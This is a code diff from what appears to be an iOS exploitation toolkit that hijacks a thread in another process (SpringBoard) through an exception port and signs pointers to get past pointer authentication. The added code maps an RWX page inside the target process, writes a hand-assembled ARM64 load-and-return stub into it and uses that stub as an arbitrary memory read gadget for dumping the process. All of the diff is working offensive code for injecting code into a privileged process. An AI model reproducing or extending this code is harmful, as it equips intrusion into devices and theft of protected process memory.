@@ -2160,6 +2160,7 @@ static BOOL RCDuoRemoteDispatchState(
     uint64_t function, const uint64_t *arguments, NSUInteger argumentCount,
     const uint64_t *calleeSavedData, NSUInteger calleeSavedCount,
     uint64_t *result, RCDuoThreadState *stateOut, BOOL quiet,
+    BOOL functionIsTargetAddress,
     krw_log_block_t logger, NSError **error,
     NSString *label) {
     if (!*pendingActive || !function || argumentCount > 8 ||
@@ -2170,7 +2171,9 @@ static BOOL RCDuoRemoteDispatchState(
     }
 
     uint64_t targetFunction = 0;
-    if (!RCDuoTranslateSharedCacheAddress(
+    if (functionIsTargetAddress) {
+        targetFunction = function;
+    } else if (!RCDuoTranslateSharedCacheAddress(
             signer, function, YES, &targetFunction, error, label)) {
         return NO;
     }
@@ -2257,8 +2260,8 @@ static BOOL RCDuoRemoteDispatch(
     return RCDuoRemoteDispatchState(
         signer, targetThread, targetOriginalOptions, exceptionPort,
         pending, pendingActive, function, arguments, argumentCount,
-        calleeSavedData, calleeSavedCount, result, NULL, NO, logger, error,
-        label);
+        calleeSavedData, calleeSavedCount, result, NULL, NO, NO, logger,
+        error, label);
 }
 
 static uint64_t RCDuoClass(RCDuoPACSigner *signer, const char *name) {
@@ -2653,9 +2656,11 @@ typedef struct {
     uint64_t mallocFn;
     uint64_t freeFn;
     uint64_t setjmpFn;
+    uint64_t mmapFn;
 
     uint64_t readGadget;
     int64_t readGadgetOffset;
+    BOOL readGadgetRaw;
     uint64_t scratch;
     uint64_t scratchNext;
     uint64_t scratchEnd;
@@ -2786,10 +2791,11 @@ static uint64_t RCDuoDumpResolveSymbol(RCDuoDumpContext *ctx,
     return (uint64_t)(uintptr_t)symbol;
 }
 
-static BOOL RCDuoDumpCall(RCDuoDumpContext *ctx, uint64_t localFunction,
-                          const uint64_t *arguments, NSUInteger argumentCount,
-                          uint64_t *result, RCDuoThreadState *stateOut,
-                          NSString *label) {
+static BOOL RCDuoDumpCallEx(RCDuoDumpContext *ctx, uint64_t localFunction,
+                            const uint64_t *arguments,
+                            NSUInteger argumentCount, BOOL rawFunction,
+                            uint64_t *result,
+                            RCDuoThreadState *stateOut, NSString *label) {
     if (!ctx || RCDuoDumpHasError(ctx)) return NO;
     uint64_t value = 0;
     RCDuoThreadState state = {0};
@@ -2797,12 +2803,20 @@ static BOOL RCDuoDumpCall(RCDuoDumpContext *ctx, uint64_t localFunction,
             ctx->signer, ctx->targetThread, ctx->targetOriginalOptions,
             ctx->exceptionPort, ctx->pending, ctx->pendingActive,
             localFunction, arguments, argumentCount, NULL, 0,
-            &value, &state, YES, nil, ctx->error, label)) {
+            &value, &state, YES, rawFunction, nil, ctx->error, label)) {
         return NO;
     }
     if (result) *result = value;
     if (stateOut) *stateOut = state;
     return YES;
+}
+
+static BOOL RCDuoDumpCall(RCDuoDumpContext *ctx, uint64_t localFunction,
+                          const uint64_t *arguments, NSUInteger argumentCount,
+                          uint64_t *result, RCDuoThreadState *stateOut,
+                          NSString *label) {
+    return RCDuoDumpCallEx(ctx, localFunction, arguments, argumentCount, NO,
+                           result, stateOut, label);
 }
 
 static uint64_t RCDuoDumpScratchAlloc(RCDuoDumpContext *ctx, size_t bytes) {
@@ -2921,8 +2935,8 @@ static BOOL RCDuoDumpRead64(RCDuoDumpContext *ctx, uint64_t address,
     uint64_t arguments[1] = {input};
     RCDuoThreadState state = {0};
     uint64_t result = 0;
-    if (!RCDuoDumpCall(ctx, ctx->readGadget, arguments, 1, &result, &state,
-                       label)) {
+    if (!RCDuoDumpCallEx(ctx, ctx->readGadget, arguments, 1,
+                         ctx->readGadgetRaw, &result, &state, label)) {
         return NO;
     }
     *valueOut = state.x[0];
@@ -3276,7 +3290,38 @@ static BOOL RCDuoDumpSpringBoardSettings(
         ctx->setjmpFn = RCDuoDumpResolveSymbol(ctx, "_setjmp", error);
         if (!ctx->setjmpFn) return NO;
     }
-    if (!RCDuoDumpScanForReadGadget(ctx, error)) return NO;
+    BOOL sharedGadget = RCDuoDumpScanForReadGadget(ctx, error);
+    if (!sharedGadget) {
+        // Shared cache may only carry PAC-signed returns on some builds.
+        // Fall back to a tiny ldr/ret stub on a target RWX page.
+        if (error && *error) *error = nil;
+        uint64_t mmapAddress = RCDuoDumpResolveSymbol(ctx, "mmap", error);
+        if (!mmapAddress) return NO;
+        uint64_t mmapArgs[6] = {0, 0x4000, 7, 0x1002, (uint64_t)-1, 0};
+        uint64_t stubPage = 0;
+        if (!RCDuoDumpCall(ctx, mmapAddress, mmapArgs, 6, &stubPage, NULL,
+                           @"dump-mmap-gadget")) return NO;
+        if (!stubPage || stubPage == (uint64_t)-1) {
+            return RCDuoDumpFail(ctx, 210,
+                @"shared-cache gadget missing and target RWX mmap failed");
+        }
+        static const uint8_t stub[8] = {
+            0x00, 0x00, 0x40, 0xF9, // ldr x0, [x0]
+            0xC0, 0x03, 0x5F, 0xD6, // ret
+        };
+        if (!RCDuoWriteTargetBytes(
+                ctx->signer, ctx->targetThread, ctx->targetOriginalOptions,
+                ctx->exceptionPort, ctx->pending, ctx->pendingActive,
+                ctx->setjmpFn, stubPage, stub, sizeof(stub), nil, ctx->error,
+                @"dump-write-gadget")) {
+            return NO;
+        }
+        ctx->readGadget = stubPage;
+        ctx->readGadgetOffset = 0;
+        ctx->readGadgetRaw = YES;
+        RCDuoDumpLog(ctx,
+            @"[SB-DUMP] target RWX read gadget=0x%016llx", stubPage);
+    }
 
     // Allocate target scratch and resolve mandatory classes.
     uint64_t mallocArgs[1] = {0x8000};
